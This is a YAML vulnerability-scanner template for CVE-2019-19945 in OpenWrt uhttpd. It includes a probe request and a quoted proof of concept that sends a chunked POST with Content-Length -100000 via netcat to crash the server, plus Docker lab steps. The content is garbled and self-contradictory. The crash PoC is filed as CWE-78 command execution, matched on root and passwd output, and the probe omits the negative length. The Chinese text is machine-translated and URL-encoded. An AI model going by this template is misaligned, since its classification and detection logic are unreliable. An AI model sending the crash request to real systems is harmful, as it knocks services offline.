@@ -1,0 +1,149 @@
+Id:
+VulnIde: 'vuln-Tss-5455'
+Name: 'CVE-2019-19945-OpenWrt through 18.06.5和19.x through 19.07.0-rc2具有整数签名错误'
+CVEId: 'CVE-2019-19945'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/cgi-bin/crash'
+    Headers: |-
+      Transfer-Encoding: chunked
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2019-19945-OpenWrt through 18.06.5和19.x through 19.07.0-rc2具有整数签名错误
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2019- 19945_测试%3C/p%3E
+  %3Cp%3E这是第一个提议的UTE的代码%3C/p%3E
+  %3Cp%3E1.安装Docker%3C/p%3E
+  %3Cp%3E2.构建和运行服务器%3Cbr%3E
+  cd 服务器%3Cbr%3E
+  docker Build -t server/cve。%3Cbr%3E
+  docker run -d --名称服务器-p 80：80服务器/cve%3Cbr%3E
+  4.获取服务器容器 IP%3Cbr%3E
+  Linux%3Cbr%3E
+  sudo docker容器检查服务器|grep -i IP地址%3Cbr%3E
+  Windows PowerShell%3Cbr%3E
+  Docker容器检查服务器|选择字符串“IP地址”%3Cbr%3E
+  提取IP并将其添加到命令中以构建客户端%3Cbr%3E
+  您可以通过在浏览器中转到本地主机：80来检查服务器%3Cbr%3E
+  5.构建和运行客户端%3Cbr%3E
+  通过取消对客户端/Docker文件中的CMA的注释，攻击将自动从容器的开头开始%3Cbr%3E
+  cd../ Client /%3Cbr%3E
+  docker Build --build-arg server_ip=<SERVER_IP>-t client/cve。%3Cbr%3E
+  docker run -d -p 8080：8080客户端/cve%3Cbr%3E
+  6.连接到CLient Docker%3Cbr%3E
+  码头工集装箱ls%3Cbr%3E
+  查找客户/cve容器&&附加%3Cbr%3E
+  docker exec -it%3C!-- raw HTML omitted --%3E/bin/sh%3Cbr%3E
+  7.准备好时发起攻击%3Cbr%3E
+  ./ crash.sh%3Cbr%3E
+  8.服务器将无法响应%3C/p%3E
+  %3Cp%3E#评论源代码%3Cbr%3E
+  提供评论源代码确实没有用，因为漏洞非常短%3C/p%3E
+  %3Cp%3E然后，该漏洞包括使用Netcat并向服务器发送具有负大内容长度的Post请求，该请求涉及cgi-bin/目录中的文件处理%3C/p%3E
+  %3Cp%3E执行是使用简单的netcat脚本进行的。这里引用服务器CGI bin文件夹中名为Crash的文件%3Cbr%3E
+  nc <SERVER_IP>< crash.poc%3C/p%3E
+  %3Ch1%3Ecrash.poc%3C/h1%3E
+  %3Cp%3EPOST/cgi—bin/crash HTTP/1.0是文件的名称。%3Cbr%3E
+  传输编码：分块%3Cbr%3E
+  内容长度：-100000%3C/p%3E
+  %3Cp%3E最大的问题是试图让旧版本的uhttpd在最新的docker环境中运行。%3C/p%3E
+  %3Cbr%3E%3Cbr
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9304）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109304
+  https://github.com/delicateByte/CVE-2019-19945_Test
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2019-19945-OpenWrt through 18.06.5和19.x through 19.07.0-rc2具有整数签名错误
+    Description: |
+      【语料描述】CVE-2019-19945-OpenWrt through 18.06.5和19.x through 19.07.0-rc2具有整数签名错误
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2019- 19945_测试%3C/p%3E
+      %3Cp%3E这是第一个提议的UTE的代码%3C/p%3E
+      %3Cp%3E1.安装Docker%3C/p%3E
+      %3Cp%3E2.构建和运行服务器%3Cbr%3E
+      cd 服务器%3Cbr%3E
+      docker Build -t server/cve。%3Cbr%3E
+      docker run -d --名称服务器-p 80：80服务器/cve%3Cbr%3E
+      4.获取服务器容器 IP%3Cbr%3E
+      Linux%3Cbr%3E
+      sudo docker容器检查服务器|grep -i IP地址%3Cbr%3E
+      Windows PowerShell%3Cbr%3E
+      Docker容器检查服务器|选择字符串“IP地址”%3Cbr%3E
+      提取IP并将其添加到命令中以构建客户端%3Cbr%3E
+      您可以通过在浏览器中转到本地主机：80来检查服务器%3Cbr%3E
+      5.构建和运行客户端%3Cbr%3E
+      通过取消对客户端/Docker文件中的CMA的注释，攻击将自动从容器的开头开始%3Cbr%3E
+      cd../ Client /%3Cbr%3E
+      docker Build --build-arg server_ip=<SERVER_IP>-t client/cve。%3Cbr%3E
+      docker run -d -p 8080：8080客户端/cve%3Cbr%3E
+      6.连接到CLient Docker%3Cbr%3E
+      码头工集装箱ls%3Cbr%3E
+      查找客户/cve容器&&附加%3Cbr%3E
+      docker exec -it%3C!-- raw HTML omitted --%3E/bin/sh%3Cbr%3E
+      7.准备好时发起攻击%3Cbr%3E
+      ./ crash.sh%3Cbr%3E
+      8.服务器将无法响应%3C/p%3E
+      %3Cp%3E#评论源代码%3Cbr%3E
+      提供评论源代码确实没有用，因为漏洞非常短%3C/p%3E
+      %3Cp%3E然后，该漏洞包括使用Netcat并向服务器发送具有负大内容长度的Post请求，该请求涉及cgi-bin/目录中的文件处理%3C/p%3E
+      %3Cp%3E执行是使用简单的netcat脚本进行的。这里引用服务器CGI bin文件夹中名为Crash的文件%3Cbr%3E
+      nc <SERVER_IP>< crash.poc%3C/p%3E
+      %3Ch1%3Ecrash.poc%3C/h1%3E
+      %3Cp%3EPOST/cgi—bin/crash HTTP/1.0是文件的名称。%3Cbr%3E
+      传输编码：分块%3Cbr%3E
+      内容长度：-100000%3C/p%3E
+      %3Cp%3E最大的问题是试图让旧版本的uhttpd在最新的docker环境中运行。%3C/p%3E
+      %3Cbr%3E%3Cbr
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9304）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9304)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9304). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
